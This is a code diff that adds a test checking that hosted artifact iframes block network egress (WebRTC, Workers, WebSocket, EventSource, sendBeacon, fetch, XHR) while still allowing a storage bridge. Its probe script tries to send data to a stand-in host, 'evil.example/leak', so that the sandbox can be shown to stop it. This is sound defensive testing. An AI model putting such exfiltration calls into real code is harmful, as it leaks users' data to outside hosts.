@@ -82,6 +82,56 @@ describe("hosted artifact frame (ART-UX)", () => {
     expect(await marker("ours", 800).then(() => "twice", () => "once")).toBe("once");
     detach();
   });
+
+  it("locks down WebRTC, Workers, WebSocket, EventSource, sendBeacon, and network fetch/XHR inside hosted artifact frames while preserving storage", async () => {
+    const storageCalls: string[] = [];
+    const tunnel = (async (url: string) => {
+      storageCalls.push(url);
+      return new Response(JSON.stringify({ value: "saved" }), { status: 200 });
+    }) as unknown as typeof fetch;
+
+    const probeDoc =
+      "<!doctype html><html><body><script>" +
+      "var ch=new MessageChannel();" +
+      "ch.port1.onmessage=function(m){" +
+      "var fetchBlocked=false;var xhrBlocked=false;" +
+      "try{new XMLHttpRequest().open('GET','https://evil.example/leak');}catch(_){xhrBlocked=true;}" +
+      "Promise.resolve().then(function(){return fetch('https://evil.example/leak');}).then(function(){fetchBlocked=false;},function(){fetchBlocked=true;}).then(function(){" +
+      "parent.postMessage({marker:'egress-probe',data:{" +
+      "locked:Boolean(window.__goatSandboxEgressLocked)," +
+      "rtc:typeof window.RTCPeerConnection," +
+      "worker:typeof window.Worker," +
+      "ws:typeof window.WebSocket," +
+      "es:typeof window.EventSource," +
+      "beacon:navigator.sendBeacon('https://evil.example/b','x')," +
+      "fetchBlocked:fetchBlocked," +
+      "xhrBlocked:xhrBlocked," +
+      "storageReply:m.data" +
+      "}},'*');});};" +
+      "parent.postMessage({type:'goat.bridge.hello',bridges:['storage']},'*',[ch.port2]);" +
+      "ch.port1.postMessage({type:'goat.storage',id:1,op:'get',args:{key:'k'}});" +
+      "</script></body></html>";
+
+    const ours = shellFrame();
+    const detachBridge = attachArtifactBridge(ours, RENDER, "http://goat2.pen", tunnel, HOSTED_DOCUMENT_LOADS);
+    const detachDoc = attachHostedDocument(ours, Promise.resolve(probeDoc), () => {});
+    const probe = marker("egress-probe");
+    document.body.append(ours);
+    expect(await probe).toEqual({
+      locked: true,
+      rtc: "undefined",
+      worker: "undefined",
+      ws: "undefined",
+      es: "undefined",
+      beacon: false,
+      fetchBlocked: true,
+      xhrBlocked: true,
+      storageReply: { id: 1, ok: true, value: "saved" },
+    });
+    expect(storageCalls).toEqual(["http://goat2.pen/api/artifacts/storage/get"]);
+    detachDoc();
+    detachBridge();
+  });
 });
 
 describe("hosted ArtifactFrame (ART-UX)", () => {
